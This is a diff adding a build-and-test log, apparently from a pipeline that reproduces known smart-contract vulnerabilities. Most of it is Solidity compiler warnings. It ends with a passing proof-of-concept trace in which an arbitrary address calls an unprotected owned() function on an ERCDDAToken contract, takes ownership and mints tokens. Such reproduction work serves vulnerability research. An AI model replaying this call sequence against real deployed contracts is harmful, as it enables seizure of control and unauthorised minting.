@@ -1,0 +1,120 @@
+### ac_cve_extra__ethereum_0x9b481067ef9773d52efd0fb5b665a5dc0c8e1a68 start 2026-12-03T15:58:03+00:00
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1584:69:
+     |
+1584 |     function assertNotEq(bytes calldata left, bytes calldata right, string calldata error) external pure;
+     |                                                                     ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1590:71:
+     |
+1590 |     function assertNotEq(bool[] calldata left, bool[] calldata right, string calldata error) external pure;
+     |                                                                       ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1596:77:
+     |
+1596 |     function assertNotEq(uint256[] calldata left, uint256[] calldata right, string calldata error) external pure;
+     |                                                                             ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1602:75:
+     |
+1602 |     function assertNotEq(int256[] calldata left, int256[] calldata right, string calldata error) external pure;
+     |                                                                           ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1611:77:
+     |
+1611 |     function assertNotEq(address[] calldata left, address[] calldata right, string calldata error) external pure;
+     |                                                                             ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1617:77:
+     |
+1617 |     function assertNotEq(bytes32[] calldata left, bytes32[] calldata right, string calldata error) external pure;
+     |                                                                             ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1623:75:
+     |
+1623 |     function assertNotEq(string[] calldata left, string[] calldata right, string calldata error) external pure;
+     |                                                                           ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1629:73:
+     |
+1629 |     function assertNotEq(bytes[] calldata left, bytes[] calldata right, string calldata error) external pure;
+     |                                                                         ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1632:55:
+     |
+1632 |     function assertNotEq(uint256 left, uint256 right, string calldata error) external pure;
+     |                                                       ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1638:53:
+     |
+1638 |     function assertNotEq(int256 left, int256 right, string calldata error) external pure;
+     |                                                     ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1644:55:
+     |
+1644 |     function assertNotEq(address left, address right, string calldata error) external pure;
+     |                                                       ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1650:55:
+     |
+1650 |     function assertNotEq(bytes32 left, bytes32 right, string calldata error) external pure;
+     |                                                       ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1656:41:
+     |
+1656 |     function assertTrue(bool condition, string calldata error) external pure;
+     |                                         ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (4591): There are more than 256 warnings. Ignoring the rest.
+Warning: AST source not found for /ws/c4/ac_cve_extra__ethereum_0x9b481067ef9773d52efd0fb5b665a5dc0c8e1a68/contracts/ethereum/cve_access_control/0x9b481067ef9773d52efd0fb5b665a5dc0c8e1a68_ERCDDAToken/ERCDDAToken.sol
+### build_exit=0
+No files changed, compilation skipped
+
+Ran 1 test for poc/ac_cve_extra__ethereum_0x9b481067ef9773d52efd0fb5b665a5dc0c8e1a68/ERCDDAToken_poc.t.sol:ERCDDAToken_poc
+[PASS] test_owned_attackerTakesOwnership() (gas: 139990)
+Traces:
+  [139990] ERCDDAToken_poc::test_owned_attackerTakesOwnership()
+    ├─ [2567] ERCDDAToken::owner() [staticcall]
+    │   └─ ← [Return] 0x000000000000000000000000000000000000d0D0
+    ├─ [0] VM::assertTrue(true) [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Return]
+    ├─ [23886] ERCDDAToken::mintToken(0x0000000000000000000000000000000000000Bad, 1000)
+    │   └─ ← [Revert] EvmError: Revert
+    ├─ [0] VM::assertFalse(false, "privileged call blocked before") [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Return]
+    ├─ [26435] ERCDDAToken::owned()
+    │   └─ ← [Stop]
+    ├─ [0] VM::assertTrue(true, "unprivileged call to owned succeeds") [staticcall]
+    │   └─ ← [Return]
+    ├─ [2567] ERCDDAToken::owner() [staticcall]
+    │   └─ ← [Return] 0x0000000000000000000000000000000000000Bad
+    ├─ [0] VM::assertEq(0x0000000000000000000000000000000000000Bad, 0x0000000000000000000000000000000000000Bad, "attacker is now owner") [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Return]
+    ├─ [51170] ERCDDAToken::mintToken(0x0000000000000000000000000000000000000Bad, 1000)
+    │   └─ ← [Stop]
+    ├─ [0] VM::assertTrue(true, "privileged call allowed after") [staticcall]
+    │   └─ ← [Return]
+    └─ ← [Stop]
+
+Suite result: ok. 1 passed; 0 failed; 0 skipped; finished in 713.51µs (189.41µs CPU time)
+
+Ran 1 test suite in 9.23ms (713.51µs CPU time): 1 tests passed, 0 failed, 0 skipped (1 total tests)
+### test_exit=0
